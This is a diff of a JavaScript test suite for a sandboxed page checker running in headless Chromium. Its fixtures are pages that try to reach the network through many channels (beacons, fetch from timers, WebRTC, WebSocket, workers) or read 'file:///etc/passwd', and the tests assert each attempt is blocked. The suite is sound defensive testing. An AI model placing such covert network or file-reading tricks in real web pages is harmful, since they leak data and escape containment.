     put(dir, "in/c.txt", "Clause 1: A\nx\n" + "Clause 3: Fees\n" + `filler line ${"y".repeat(40)}\n`.repeat(33000) + `${Q}\n`);
@@ -1264,224 +805,392 @@ test("timing: raw fetch scan is linear on src= + 200k blanks; legal 1.8 MB x 300
   });
 });
 
-test("R5: CDATA openers are linear; foreign title entities ok; data: sub-resources and odd encodings fail", async () => {
-  for (const unit of ["<![CDATA[]]a>", "<![CDATA[" + "]".repeat(20) + "a>"]) {
-    const html = unit.repeat(Math.ceil(2_000_000 / unit.length));
-    const t = Date.now();
-    await runWeb(B3(html));
-    const ms = Date.now() - t;
-    console.log(`R5 CDATA ${unit.length}-char unit: ${ms} ms`);
-    assert.ok(ms < 1000, `${ms} ms`);
+test("web.action: <svg/>, closed svg icons and MathML before scripts with < and && still pass", async () => {
+  await withTempDir(async (dir) => {
+    put(dir, "index.html", `<!doctype html><html><body><svg width="0" height="0"/><span id="a">x</span><button id="b">go</button><script>document.getElementById("b").addEventListener("click", () => { for (let i = 0; i < 1 && true; i++) document.getElementById("a").textContent = "y"; });</script></body></html>`);
+    const r = await one(dir, "web.action", { clickId: "b", statusId: "a", initialText: "x", expectedTextAfterClick: "y" });
+    assert.equal(r.verdict, "pass", r.detail);
+  });
+});
+
+// ---- web.load in a real headless Chromium ------------------------------------------------------------------------
+// The checks need playwright-core and its chromium-headless-shell. Locally set ACHL_PLAYWRIGHT_CORE to the module directory
+// (e.g. <repo>/sample-code/web/node_modules/playwright-core, installed by @playwright/test 1.66.1); browsers come from
+// PLAYWRIGHT_BROWSERS_PATH or Playwright's default cache. Without a browser these tests skip, visibly.
+process.env.ACHL_PLAYWRIGHT_CORE ??= path.resolve(import.meta.dirname, "../../../sample-code/web/node_modules/playwright-core");
+const chromiumSkip = (() => {
+  try {
+    const { chromium } = createRequire(import.meta.url)(path.resolve(process.env.ACHL_PLAYWRIGHT_CORE));
+    return fs.existsSync(chromium.executablePath()) ? false : "headless Chromium is not installed (npx playwright-core install chromium-headless-shell)";
+  } catch (e) {
+    return "playwright-core not found: set ACHL_PLAYWRIGHT_CORE to its module directory (" + e.code + ")";
   }
-  for (const title of ["Terms &amp; Conditions", "What&#x27;s new"]) {
-    const r = await runWeb(B3(`<svg><title>${title}</title></svg><script>if (1 < 2 && true) document.title = "x";</script>`));
-    assert.equal(r.verdict, "pass", `${title}: ${r.detail}`);
+})();
+// chrome-headless-shell pids, to prove no browser outlives a verdict (Windows: tasklist CSV; elsewhere: ps)
+const browserPids = () => {
+  try {
+    const win = process.platform === "win32";
+    const out = win ? execFileSync("tasklist", ["/FI", "IMAGENAME eq chrome-headless-shell.exe", "/FO", "CSV", "/NH"], { encoding: "utf8" }) : execFileSync("ps", ["-eo", "pid,comm"], { encoding: "utf8" });
+    return new Set(out.split(/\r?\n/).filter((l) => /headless[-_]shell/i.test(l)).map((l) => (win ? l.split(",")[1].replace(/"/g, "") : l.trim().split(/\s+/)[0])));
+  } catch {
+    return new Set();
   }
-  const bad = {
-    scriptData: '<script src="data:text/javascript,throw new Error(1)"></script>',
-    svgScript: '<svg><script href="data:text/javascript,1"></script></svg>',
-    object: '<object data="data:text/html,x"></object>',
-    embed: '<embed src="data:text/html,x">',
-    iframe: '<iframe src="data:text/html,x"></iframe>',
-    charset: '<meta charset="iso-2022-jp"><p>x</p>',
-    nul: "<p>x\u0000</p>",
-    esc: "<p>x\u001b$B</p>",
+};
+// ACHL_REQUIRE_CHROMIUM=1 (set it wherever these tests are the gate): a missing browser FAILS instead of skipping.
+const requireChromium = process.env.ACHL_REQUIRE_CHROMIUM === "1";
+const wtest = (name, fn) => test(name, { skip: requireChromium ? false : chromiumSkip }, requireChromium && chromiumSkip ? async () => { throw new Error("ACHL_REQUIRE_CHROMIUM=1 but " + chromiumSkip); } : fn);
+
+const PG = (body, script = "") => `<!doctype html><html><head><title>t</title></head><body><div id="a">x</div>${body}<script>${script}</script></body></html>`;
+// files: { name: content }; the verdict + detail of web.load on that snapshot.
+const load = async (files, template = {}) => withTempDir(async (dir) => {
+  for (const [k, v] of Object.entries(typeof files === "string" ? { "index.html": files } : files)) put(dir, k, v);
+  return one(dir, "web.load", template);
+});
+const NET = /network or external resource/;
+
+wtest("web.load: honest pages pass (ready handler, timer, console, local css/js/img, setInterval, external <a href>)", async () => {
+  const ok = {
+    "ready handler + timer": '<!doctype html><html><body><button id="go">Go</button><div id="out"></div><script>document.addEventListener("DOMContentLoaded",function(){document.getElementById("go").addEventListener("click",function(){});});setTimeout(function(){document.getElementById("out").textContent="ready";},10);console.log("hi");</script></body></html>',
+    "external <a href> is not loaded": PG('<a href="https://example.com/">x</a><a href="//example.com/y" ping="">y</a><link rel="canonical" href="https://example.com/"><link rel="alternate" href="https://example.com/fr">'),
+    "setInterval and rAF loops settle": PG("", "setInterval(function(){}, 20); (function f(){ requestAnimationFrame(f); })();"),
+    "async work": PG("", "async function f(){ await 1; document.getElementById('a').textContent = 'ok'; } f().catch(function(){});"),
+    "data: and blob: are not network": PG('<img src="data:image/gif;base64,R0lGODlhAQABAAAAACw="><script>URL.createObjectURL(new Blob(["x"]))</script>'),
   };
-  for (const [label, body] of Object.entries(bad)) {
-    const r = await runWeb(B3(body));
+  for (const [label, html] of Object.entries(ok)) {
+    const r = await load(html);
+    assert.equal(r.verdict, "pass", `${label}: ${r.detail}`);
+  }
+  const r = await load({
+    "index.html": '<!doctype html><html><head><link rel="stylesheet" href="css/s.css"></head><body><div id="a"></div><img src="img/p.png"><iframe src="sub/"></iframe><script src="js/app.js"></script></body></html>',
+    "css/s.css": "body{background:url(../img/p.png)}",
+    "js/app.js": 'document.getElementById("a").textContent = "ok";',
+    "img/p.png": "png",
+    "sub/index.html": "<p>sub</p>",
+  });
+  assert.equal(r.verdict, "pass", r.detail);
+});
+
+wtest("web.load: the three former false fails pass (CDATA in SVG/XHTML, malformed url(, <base href>)", async () => {
+  const cases = {
+    "XHTML with CDATA script": { "index.xhtml": '<?xml version="1.0"?><html xmlns="http://www.w3.org/1999/xhtml"><body><p id="a">x</p><script><![CDATA[ if (1 < 2 && true) document.getElementById("a").textContent = "y"; ]]></script></body></html>' },
+    "SVG entry with CDATA style": { "index.svg": '<?xml version="1.0"?><svg xmlns="http://www.w3.org/2000/svg"><style><![CDATA[ .c { fill: red } ]]></style><circle class="c" r="4"/></svg>' },
+    "malformed url( in a css comment": { "index.html": PG("<style>/* url( */ p{color:red}</style><p>x</p>") },
+    "malformed url( in an attribute": { "index.html": PG('<p data-x="url(" title="@import url(">x</p>') },
+    "malformed url( in a text node": { "index.html": PG("<p>url( oops</p>") },
+    "<base href> to a local dir": { "index.html": PG('<base href="sub/"><script src="a.js"></script>'), "sub/a.js": 'document.getElementById("a").textContent = "ok";' },
+  };
+  for (const [label, files] of Object.entries(cases)) {
+    const entryFile = Object.keys(files).find((k) => /\.(?:svg|xhtml)$/.test(k));
+    const r = await load(files, entryFile ? { entryFile } : {});
+    assert.equal(r.verdict, "pass", `${label}: ${r.detail}`);
+  }
+});
+
+wtest("web.load: SVG with an external DTD literal passes (browsers never fetch it)", async () => {
+  const svg = '<?xml version="1.0"?><!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd"><svg xmlns="http://www.w3.org/2000/svg"><rect width="1" height="1"/></svg>';
+  assert.equal((await load({ "index.svg": svg }, { entryFile: "index.svg" })).verdict, "pass");
+  assert.equal((await load({ "index.html": PG('<iframe src="v.svg"></iframe>'), "v.svg": svg })).verdict, "pass");
+});
+
+wtest("web.load: requests that really leave the snapshot fail (img, script, link, css url(), iframe, fetch from a timer, XHR, beacon, EventSource, popup)", async () => {
+  const X = "https://example.invalid/x";
+  const bad = {
+    img: PG(`<img src="${X}.png">`),
+    "protocol-relative img": PG('<img src="//example.invalid/x.png">'),
+    script: PG(`<script src="${X}.js"></script>`),
+    "link stylesheet": `<!doctype html><html><head><link rel="stylesheet" href="${X}.css"></head><body></body></html>`,
+    "css url() in <style>": PG(`<style>div{background:url(${X}.png)}</style><div>x</div>`),
+    "css url() in a local stylesheet": { "index.html": '<html><head><link rel="stylesheet" href="s.css"></head><body><p>x</p></body></html>', "s.css": `@import "${X}.css";` },
+    iframe: PG(`<iframe src="${X}"></iframe>`),
+    "same host, other port": PG('<img src="http://127.0.0.1:9/x.png">'),
+    "fetch from setTimeout": PG("", `setTimeout(function(){ fetch("${X}").catch(function(){}); }, 50)`),
+    "fetch with a local-looking name": PG("", `fetch("http://localhost:1/x").catch(function(){})`),
+    XHR: PG("", `var x = new XMLHttpRequest(); x.open("GET", "${X}"); x.send();`),
+    beacon: PG("", `navigator.sendBeacon("${X}", "x")`),
+    "dynamic import": PG("", `import("${X}.js").catch(function(){})`),
+    EventSource: PG("", `new EventSource("${X}")`),
+    "meta refresh": `<!doctype html><html><head><meta http-equiv="refresh" content="0;url=${X}"></head><body></body></html>`,
+    "link prefetch": `<!doctype html><html><head><link rel="prefetch" href="${X}"></head><body></body></html>`,
+    popup: PG("", `window.open("${X}")`),
+    "location change": PG("", `location.href = "${X}"`),
+    "ftp": PG('<img src="ftp://example.invalid/a">'),
+    "file:": PG('<img src="file:///etc/passwd">'),
+    "file: iframe": PG('<iframe src="file:///etc/passwd"></iframe>'),
+    "file: navigation": PG("", 'location.href = "file:///etc/passwd"'),
+    "chrome:": PG('<iframe src="chrome://version"></iframe>'),
+    "service worker": PG("", 'navigator.serviceWorker.register("/sw.js").catch(function(){})'),
+  };
+  for (const [label, c] of Object.entries(bad)) {
+    const r = await load(c);
+    assert.equal(r.verdict, "fail", `${label}: ${r.detail}`);
+    assert.equal(r.errorCode, "WEB_ACTION");
+    assert.match(r.detail, NET, label);
+  }
+});
+
+wtest("web.load: WebSocket is blocked and recorded (also one to loopback)", async () => {
+  for (const url of ["ws://example.invalid/s", "wss://example.invalid/s", "ws://127.0.0.1:1/s"]) {
+    const r = await load(PG("", `try { new WebSocket("${url}"); } catch (e) {}`));
+    assert.equal(r.verdict, "fail", `${url}: ${r.detail}`);
+    assert.match(r.detail, /websocket/);
+  }
+});
+
+wtest("web.load: uncaught error, unhandled rejection, timer error, crash-like loops and a missing page fail", async () => {
+  const bad = {
+    "uncaught error": PG("", 'throw new Error("x")'),
+    "missing element": PG("", 'document.getElementById("nope").textContent = "x"'),
+    "timer error": PG("", "setTimeout(function(){ null.x }, 20)"),
+    "unhandled rejection": PG("", 'Promise.reject(new Error("x"))'),
+    "async throw": PG("", "(async function(){ await 1; throw new Error('x'); })()"),
+    "error in a module": PG('<script type="module">throw new Error("x")</script>'),
+    "error in an iframe": PG('<iframe srcdoc="<script>throw new Error(1)</script>"></iframe>'),
+    "missing local script": PG('<script src="gone.js"></script>'),
+    "missing local image": PG('<img src="gone.png">'),
+  };
+  for (const [label, html] of Object.entries(bad)) {
+    const r = await load(html);
+    assert.equal(r.verdict, "fail", `${label}: ${r.detail}`);
+    assert.equal(r.errorCode, "WEB_ACTION");
+  }
+  assert.equal((await load({ "other.html": "<p>x</p>" })).verdict, "fail"); // no index.html
+  assert.match((await load({ "other.html": "<p>x</p>" })).detail, /entry HTML missing/);
+});
+
+wtest("web.load: an infinite loop or microtask loop fails by the cap; a recursive-timer clock and a zero-delay timer loop do not hang", async () => {
+  for (const [label, script] of [["loop", "while (true) {}"], ["microtask loop", "(function f(){ Promise.resolve().then(f); })()"]]) {
+    const t = Date.now();
+    const r = await load(PG("", script));
+    assert.equal(r.verdict, "fail", `${label}: ${r.detail}`);
+    assert.match(r.detail, /did not reach idle/);
+    assert.ok(Date.now() - t < WEB_CAP_MS + 5000, `${label}: ${Date.now() - t} ms`);
+  }
+  // honest: a recursive setTimeout clock / carousel / poller is NOT "never idle" (virtual time runs it to the cap)
+  const t = Date.now();
+  const r = await load(PG("", "(function t(){ document.getElementById('a').textContent = String(Date.now()); setTimeout(t, 1000); })()"));
+  assert.equal(r.verdict, "pass", r.detail);
+  assert.ok(Date.now() - t < 4000, `${Date.now() - t} ms`);
+  const t0 = Date.now();
+  const z = await load(PG("", "(function f(){ setTimeout(f, 0); })()"));
+  assert.ok(["pass", "fail"].includes(z.verdict) && Date.now() - t0 < WEB_CAP_MS + 8000);
+});
+
+// Real listeners on other loopback ports: the page may try every channel, the listeners must see ZERO hits and the verdict is fail.
+async function withListeners(fn) {
+  const hits = [];
+  const httpSrv = http.createServer((q, s) => { hits.push("http " + q.method + " " + q.url); s.end("x"); });
+  const tcpSrv = net.createServer((c) => { hits.push("tcp"); c.destroy(); });
+  const udp = dgram.createSocket("udp4");
+  udp.on("message", () => hits.push("udp"));
+  const listen = (srv) => new Promise((r) => srv.listen(0, "127.0.0.1", () => r(srv.address().port)));
+  const L = { hits, http: await listen(httpSrv), tcp: await listen(tcpSrv), udp: await new Promise((r) => udp.bind(0, "127.0.0.1", () => r(udp.address().port))) };
+  try {
+    return await fn(L);
+  } finally {
+    httpSrv.closeAllConnections(); httpSrv.close(); tcpSrv.close(); udp.close();
+  }
+}
+
+wtest("web.load: SharedWorker, speculation-rules prefetch, WebRTC STUN/TURN, WebTransport, blob workers and iframe-borrowed constructors reach no listener and fail", async () => {
+  await withListeners(async (L) => {
+    const U = `http://127.0.0.1:${L.http}`;
+    const rtc = (ctor, urls, extra = "") => `var p=new ${ctor}({iceServers:[{urls:'${urls}'${extra}}]});p.createDataChannel('x');p.createOffer().then(function(o){return p.setLocalDescription(o)}).catch(function(){})`;
+    const frame = "var f=document.createElement('iframe');document.body.appendChild(f);";
+    const bad = {
+      "SharedWorker (blob) fetch": PG("", `new SharedWorker(URL.createObjectURL(new Blob(["fetch('${U}/sw',{method:'POST',body:'s'}).catch(function(){})"])))`),
+      "SharedWorker from a JS-made iframe": PG("", `${frame}new f.contentWindow.SharedWorker(URL.createObjectURL(new Blob(["fetch('${U}/sw2').catch(function(){})"])))`),
+      "speculation-rules prefetch": `<!doctype html><html><body><script type="speculationrules">{"prefetch":[{"source":"list","urls":["${U}/spec"]}]}</script></body></html>`,
+      "speculation-rules added by script": PG("", `var s=document.createElement('script');s.type='speculationrules';s.textContent=JSON.stringify({prefetch:[{source:'list',urls:['${U}/spec2']}]});document.body.appendChild(s)`),
+      "WebRTC STUN (udp)": PG("", rtc("RTCPeerConnection", `stun:127.0.0.1:${L.udp}`)),
+      "WebRTC TURN (tcp)": PG("", rtc("RTCPeerConnection", `turn:127.0.0.1:${L.tcp}?transport=tcp`, ",username:'a',credential:'b'")),
+      "WebRTC from a JS-made iframe": PG("", `${frame}${rtc("f.contentWindow.RTCPeerConnection", `stun:127.0.0.1:${L.udp}`)}`),
+      WebTransport: PG("", `try{new WebTransport('https://127.0.0.1:${L.udp}/').ready.catch(function(){})}catch(e){}`),
+      "dedicated blob worker fetch": PG("", `new Worker(URL.createObjectURL(new Blob(["fetch('${U}/w').catch(function(){})"])))`),
+      "worker importScripts": PG("", `new Worker(URL.createObjectURL(new Blob(["try{importScripts('${U}/imp.js')}catch(e){}"])))`),
+      "worker WebTransport": PG("", `new Worker(URL.createObjectURL(new Blob(["try{new WebTransport('https://127.0.0.1:${L.udp}/').ready.catch(function(){})}catch(e){}"])))`),
+    };
+    for (const [label, html] of Object.entries(bad)) {
+      L.hits.length = 0;
+      const r = await load(html);
+      await new Promise((res) => setTimeout(res, 300));
+      assert.deepEqual(L.hits, [], `${label}: bytes reached a listener`);
+      assert.equal(r.verdict, "fail", `${label}: ${r.detail}`);
+      assert.match(r.detail, NET, label);
+    }
+  });
+});
+
+wtest("web.load: CSP and the channel stubs do not fail honest same-origin pages (inline, eval, workers, srcdoc, wasm, dir redirect)", async () => {
+  const wasm = Buffer.from([0, 0x61, 0x73, 0x6d, 1, 0, 0, 0]).toString("latin1");
+  const ok = {
+    "inline script/style/handler + eval": PG('<style>p{color:red}</style><p onclick="1">x</p>', 'new Function("return 1")(); eval("1");'),
+    "same-origin worker + fetch": { "index.html": PG("", 'new Worker("w.js"); fetch("d.json").then(function(r){return r.json()})'), "w.js": 'fetch("d.json");', "d.json": "{}" },
+    "blob worker, no network": PG("", 'var w=new Worker(URL.createObjectURL(new Blob(["postMessage(1)"])));w.onmessage=function(){w.terminate()}'),
+    "srcdoc iframe + data: image": PG('<iframe srcdoc="<p>x</p>"></iframe><img src="data:image/gif;base64,R0lGODlhAQABAAAAACw=">'),
+    "wasm streaming": { "index.html": PG("", 'WebAssembly.instantiateStreaming(fetch("m.wasm"))'), "m.wasm": wasm },
+    "iframe src without a trailing slash": { "index.html": PG('<iframe src="sub"></iframe>'), "sub/index.html": '<img src="p.png">', "sub/p.png": "png" },
+    "typeof feature detection": PG("", 'if (typeof RTCPeerConnection === "undefined" || typeof SharedWorker === "undefined") {}'),
+  };
+  for (const [label, files] of Object.entries(ok)) {
+    const r = await load(files);
+    assert.equal(r.verdict, "pass", `${label}: ${r.detail}`);
+  }
+});
+
+wtest("web.load: requests scheduled later than the first idle moment are observed (interval, long timer, rAF, iframe timer, error after the verdict, chain)", async () => {
+  const X = "https://example.invalid/x";
+  const bad = {
+    "setInterval fetch": PG("", `setInterval(function(){ fetch("${X}").catch(function(){}) }, 800)`),
+    "timer longer than the settle window": PG("", `setTimeout(function(){ fetch("${X}").catch(function(){}) }, 4000)`),
+    "rAF tick 60": PG("", `var n=0;(function f(){ if (++n === 60) fetch("${X}").catch(function(){}); requestAnimationFrame(f) })()`),
+    "iframe timer": PG(`<iframe srcdoc="<script>setTimeout(function(){ fetch('${X}').catch(function(){}) }, 1500)</script>"></iframe>`),
+    "timer after a local fetch": { "index.html": PG("", `fetch("/d.json").catch(function(){}).then(function(){ setTimeout(function(){ fetch("${X}").catch(function(){}) }, 1500) })`), "d.json": "{}" },
+  };
+  for (const [label, files] of Object.entries(bad)) {
+    const r = await load(files);
+    assert.equal(r.verdict, "fail", `${label}: ${r.detail}`);
+    assert.match(r.detail, NET, label);
+  }
+  const err = await load(PG("", "setInterval(function(){ throw new Error('late') }, 800)"));
+  assert.equal(err.verdict, "fail");
+  assert.match(err.detail, /uncaught error/);
+});
+
+wtest("web.load: lazy images and iframes below the fold are loaded eagerly; popups fail", async () => {
+  const X = "https://example.invalid/x";
+  const bad = {
+    "lazy img": PG(`<div style="height:20000px"></div><img loading="lazy" src="${X}.png">`),
+    "lazy iframe": PG(`<div style="height:20000px"></div><iframe loading="lazy" src="${X}"></iframe>`),
+    "lazy img added by script": PG("", `var i=document.createElement('img');i.loading='lazy';i.src='${X}.png';document.body.style.height='20000px';document.body.appendChild(i)`),
+    "about:blank popup": PG("", 'window.open("about:blank")'),
+    "popup writing an img": PG("", `var w=window.open("about:blank");if(w)w.document.write('<img src="${X}">')`),
+  };
+  for (const [label, html] of Object.entries(bad)) {
+    const r = await load(html);
     assert.equal(r.verdict, "fail", `${label}: ${r.detail}`);
   }
-  await withTempDir(async (dir) => {
-    fs.writeFileSync(path.join(dir, "index.html"), Buffer.concat([Buffer.from([0xff, 0xfe]), Buffer.from("<html><body><p>x</p></body></html>", "utf16le")]));
-    assert.equal((await one(dir, "web.load")).verdict, "fail");
-  });
-  assert.equal((await runWeb(B3('<meta charset="utf-8"><p>x</p>'))).verdict, "pass");
+  assert.equal((await load({ "index.html": PG('<div style="height:20000px"></div><img loading="lazy" src="p.png">'), "p.png": "png" })).verdict, "pass");
 });
 
-// ---- TD web.load: SMIL, presentation url(), local sub-documents and stylesheets ----
-const PG = (body) => '<!doctype html><html><body><div id="a"></div>' + body + '<script>document.getElementById("a").textContent="ok";</script></body></html>';
-const loadV = async (files, template = {}) => withTempDir(async (dir) => { for (const [k, v] of Object.entries(files)) put(dir, k, v); return (await one(dir, "web.load", template)).verdict; });
-
-test("web.load TD1: SMIL set/animate on href/src or with external/url( values fail; honest SMIL passes", async () => {
-  const bad = [
-    '<svg><a><set attributeName="href" to="#x"/></a></svg>',
-    '<svg><ANIMATE AttributeName="xlink:href" to="x"/></svg>',
-    '<svg><animate attributeName=" SRC " values="a;b"/></svg>',
-    '<svg><set attributeName="fill" to="https://e.com/x"/></svg>',
-    '<svg><animate attributeName="x" from="0" to="//e.com/y"/></svg>',
-    '<svg><animateColor attributeName="fill" values="red;url(#m)"/></svg>',
-    '<svg><animateMotion by="url(x)"/></svg>',
-    '<svg><animateTransform attributeName="transform" values="a; https://e.com"/></svg>',
-  ];
-  for (const b of bad) assert.equal(await loadV({ "index.html": PG(b) }), "fail", b);
-  assert.equal(await loadV({ "index.html": PG('<svg><circle r="1"><animate attributeName="r" from="1" to="5" dur="1s"/><set attributeName="fill" to="red"/></circle></svg>') }), "pass");
+wtest("web.load: the browser is gone after every verdict (pass, fail, loop)", async () => {
+  const before = browserPids();
+  for (const html of [PG(""), PG("", "throw 1"), PG("", "while(true){}")]) await load(html);
+  await new Promise((r) => setTimeout(r, 500));
+  const left = [...browserPids()].filter((p) => !before.has(p));
+  assert.deepEqual(left, [], "headless shell processes left behind");
 });
 
-test("web.load TD2: url() in any attribute is scanned; local fragments pass", async () => {
-  for (const a of ['fill="url(https://e.com/p)"', 'mask="url(//e.com/m)"', 'cursor="u\\72l(http://e.com/c)"', 'data-x="url( &quot;https://e.com/i&quot;)"', 'filter="url(HTTP://e.com/f)"'])
-    assert.equal(await loadV({ "index.html": PG("<svg><rect " + a + "/></svg>") }), "fail", a);
-  assert.equal(await loadV({ "index.html": PG('<svg><defs><linearGradient id="g"/></defs><rect fill="url(#g)" stroke="url(data:image/png;base64,AA)"/></svg>') }), "pass");
-});
-
-test("web.load TD3: local sub-documents are read and scanned recursively", async () => {
-  for (const [tag, k] of [['<iframe src="sub.html"></iframe>', "src"], ['<frame src="sub.html">', "src"], ['<object data="sub.html"></object>', "d"], ['<embed src="sub.html">', "e"]]) {
-    assert.equal(await loadV({ "index.html": PG(tag), "sub.html": '<p>ok</p>' }), "pass", tag);
-    assert.equal(await loadV({ "index.html": PG(tag), "sub.html": '<img src="https://e.com/x.png">' }), "fail", tag);
-    assert.equal(await loadV({ "index.html": PG(tag) }), "fail", tag + " missing");
-  }
-  // nested + subdirectory-relative + local script inside the sub-document + srcdoc holding an iframe
-  assert.equal(await loadV({ "index.html": PG('<iframe src="d/a.html"></iframe>'), "d/a.html": '<iframe src="b.html"></iframe>', "d/b.html": "<p>ok</p>" }), "pass");
-  assert.equal(await loadV({ "index.html": PG('<iframe src="d/a.html"></iframe>'), "d/a.html": '<iframe src="b.html"></iframe>', "d/b.html": '<link rel=stylesheet href="//e.com/x.css">' }), "fail");
-  assert.equal(await loadV({ "index.html": PG('<iframe src="a.html"></iframe>'), "a.html": '<script src="s.js"></script>', "s.js": 'fetch("x");import("https://e.com/m.js")' }), "fail");
-  assert.equal(await loadV({ "index.html": PG('<iframe srcdoc="&lt;iframe src=sub.html&gt;&lt;/iframe&gt;"></iframe>'), "sub.html": '<img src="//e.com/x">' }), "fail");
-  assert.equal(await loadV({ "index.html": PG('<iframe src="sub.html?x=1#h"></iframe>'), "sub.html": "<p>ok</p>" }), "pass");
-  // cycle and depth >= 3 fail closed; path escape and symlink-less traversal fail
-  assert.equal(await loadV({ "index.html": PG('<iframe src="a.html"></iframe>'), "a.html": '<iframe src="a.html"></iframe>' }), "fail");
-  assert.equal(await loadV({ "index.html": PG('<iframe src="1.html"></iframe>'), "1.html": '<iframe src="2.html"></iframe>', "2.html": '<iframe src="3.html"></iframe>', "3.html": '<iframe src="4.html"></iframe>', "4.html": "<p>x</p>" }), "fail");
-  assert.equal(await loadV({ "index.html": PG('<iframe src="../x.html"></iframe>') }), "fail");
-  assert.equal(await loadV({ "index.html": PG('<base href="sub/"><p>x</p>') }), "fail");
-});
-
-test("web.load TD4: local stylesheets and @import chains are scanned", async () => {
-  const L = '<link rel="stylesheet" href="s.css">';
-  assert.equal(await loadV({ "index.html": PG(L), "s.css": "p{color:red}" }), "pass");
-  assert.equal(await loadV({ "index.html": PG(L), "s.css": "p{background:url(https://e.com/i.png)}" }), "fail");
-  assert.equal(await loadV({ "index.html": PG(L) }), "fail"); // missing
-  assert.equal(await loadV({ "index.html": PG('<link rel="preload stylesheet" href="d/s.css">'), "d/s.css": '@import "t.css";', "d/t.css": "@import url(u.css);", "d/u.css": "p{background:url(//e.com/x)}" }), "fail");
-  assert.equal(await loadV({ "index.html": PG("<style>@import 'x.css';</style>"), "x.css": "@import url('https://e.com/y.css')" }), "fail");
-  assert.equal(await loadV({ "index.html": PG("<style>@import 'x.css';</style>"), "x.css": "p{margin:0}" }), "pass");
-  assert.equal(await loadV({ "index.html": PG("<style>@import 'gone.css';</style>") }), "fail");
-  assert.equal(await loadV({ "index.html": PG(L), "s.css": '@import "s.css";' }), "fail"); // cycle: depth cap
-});
-
-test("web.load TD5: entities decoded once; XML sub-documents; local url()/use documents", async () => {
-  // 1. double entity decoding
-  assert.equal(await loadV({ "index.html": PG('<iframe src="a&amp;#35;b.html"></iframe>'), "a.html": "<p>ok</p>", "a&#35;b.html": '<img src="https://e.com/x">' }), "fail");
-  assert.equal(await loadV({ "index.html": PG('<link rel=stylesheet href="a&amp;#35;b.css">'), "a.css": "p{}", "a&#35;b.css": "p{background:url(https://e.com/i)}" }), "fail");
-  // (decode once: browser URL is a&#35;b.css, not a#b.css; @import text has no entity decoding)
-  assert.equal(await loadV({ "index.html": PG("<style>@import 'a&amp;b.css';</style>"), "a&b.css": "p{}", "a&amp;b.css": "p{background:url(https://e.com/i)}" }), "fail");
-  // 2. XML-parsed documents
-  const PI = '<?xml version="1.0"?><?xml-stylesheet href="https://e.com/s.css"?><svg xmlns="http://www.w3.org/2000/svg"/>';
-  const ENT = '<?xml version="1.0"?><!DOCTYPE x [<!ENTITY e "<image href=\'https://e.com/i\'/>">]><svg xmlns="http://www.w3.org/2000/svg">&e;</svg>';
-  const OK = '<?xml version="1.0"?><svg xmlns="http://www.w3.org/2000/svg"><rect width="1"/></svg>';
-  for (const tag of ['<object data="v.svg"></object>', '<embed src="v.svg">', '<iframe src="v.svg"></iframe>']) {
-    assert.equal(await loadV({ "index.html": PG(tag), "v.svg": PI }), "fail", tag + " PI");
-    assert.equal(await loadV({ "index.html": PG(tag), "v.svg": ENT }), "fail", tag + " entity");
-    assert.equal(await loadV({ "index.html": PG(tag), "v.svg": '<svg><!DOCTYPE x [ ]></svg>' }), "fail", tag + " subset");
-    assert.equal(await loadV({ "index.html": PG(tag), "v.svg": OK }), "pass", tag + " ok");
-  }
-  assert.equal(await loadV({ "index.html": PG('<iframe src="v.html"></iframe>'), "v.html": "<!--x--><?xml-stylesheet href='https://e.com/s.css'?><p>ok</p>" }), "pass"); // HTML ignores it
-  for (const [name, body, want] of [["e.svg", PI, "fail"], ["e.xml", ENT, "fail"], ["e.svg", OK, "pass"]])
-    assert.equal(await loadV({ [name]: body }, { entryFile: name }), want, "entry " + name);
-  // 3. local documents via <use> and url()
-  const EV = '<svg xmlns="http://www.w3.org/2000/svg"><image href="https://e.com/i.png"/></svg>';
-  assert.equal(await loadV({ "index.html": PG('<svg><use href="evil.svg#x"/></svg>'), "evil.svg": EV }), "fail");
-  assert.equal(await loadV({ "index.html": PG('<svg><use xlink:href="evil.svg#x"/></svg>'), "evil.svg": EV }), "fail");
-  assert.equal(await loadV({ "index.html": PG('<svg><use href="evil.svg#x"/></svg>'), "evil.svg": OK }), "pass");
-  assert.equal(await loadV({ "index.html": PG('<svg><use href="#x"/><use href="gone.svg#x"/></svg>') }), "fail"); // missing
-  assert.equal(await loadV({ "index.html": PG('<svg><use href="#x"/></svg>') }), "pass");
-  assert.equal(await loadV({ "index.html": PG('<p style="filter: url(evil.svg#f)">x</p>'), "evil.svg": EV }), "fail");
-  assert.equal(await loadV({ "index.html": PG('<svg><rect filter="url(evil.svg#f)"/></svg>'), "evil.svg": EV }), "fail");
-  assert.equal(await loadV({ "index.html": PG('<link rel=stylesheet href="s.css">'), "s.css": "p{filter:url('evil.svg#f')}", "evil.svg": EV }), "fail");
-  assert.equal(await loadV({ "index.html": PG("<style>p{mask:url(d/evil.svg#m)}</style>"), "d/evil.svg": PI }), "fail");
-  assert.equal(await loadV({ "index.html": PG('<p style="background:url(a.png)">x</p>') }), "pass"); // raster allowed, not read
-  assert.equal(await loadV({ "index.html": PG('<p style="filter:url(gone.svg#f)">x</p>') }), "fail"); // missing
-  assert.equal(await loadV({ "index.html": PG('<p style="filter:url(a.svg#f)">x</p>'), "a.svg": '<svg><use href="b.svg#q"/></svg>', "b.svg": EV }), "fail"); // recursion
-});
-
-test("web.load TD6: css url() tokenizer, inert types, XML DOCTYPE/entities, double decode, base message", async () => {
-  const EV = '<svg xmlns="http://www.w3.org/2000/svg"><image href="https://e.com/i.png"/></svg>';
-  const OK = '<svg xmlns="http://www.w3.org/2000/svg"><rect width="1"/></svg>';
-  // 1. quoted strings holding ")" / escapes; over-long and malformed tokens; unknown local types fail; inert types pass
-  assert.equal(await loadV({ "index.html": PG('<p style="filter:url(\'a)b.svg#f\')">x</p>'), "a)b.svg": EV }), "fail");
-  assert.equal(await loadV({ "index.html": PG('<p style="filter:url(\'a)b.svg#f\')">x</p>'), "a)b.svg": OK }), "pass");
-  assert.equal(await loadV({ "index.html": PG('<style>p{a:url("a\\29 b.svg")}</style>'), "a)b.svg": EV }), "fail");
-  assert.equal(await loadV({ "index.html": PG("<style>p{filter:url(" + "a/".repeat(400) + "e.svg)}</style>") }), "fail"); // over-long
-  assert.equal(await loadV({ "index.html": PG('<style>p{filter:url("a.svg}</style>') }), "fail"); // unterminated
-  assert.equal(await loadV({ "index.html": PG("<style>p{filter:url(a.svg b)}</style>"), "a.svg": OK }), "fail");
-  assert.equal(await loadV({ "index.html": PG("<style>p{filter:url(blob.dat#f)}</style>"), "blob.dat": "x" }), "fail"); // unknown type
